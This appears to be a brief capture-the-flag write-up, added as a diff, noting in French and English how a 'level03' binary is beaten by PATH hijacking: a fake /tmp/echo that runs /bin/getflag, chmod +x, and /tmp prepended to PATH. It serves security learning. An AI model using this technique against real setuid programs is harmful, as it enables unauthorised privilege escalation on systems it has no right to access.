@@ -1,0 +1,12 @@
+ls
+strings level03
+/usr/bin/env echo Exploit me
+https://reaper.gitbook.io/my-penetration-test-guide/guide/privilege-escalation/linux-privilege-escalation/path-hijacking
+un faux echo
+echo '/bin/getflag' > /tmp/echo
+les permissions d'execution
+chmod +x /tmp/echo
+modification du variable de path :
+export PATH=/tmp:$PATH
+./level03
+he give token
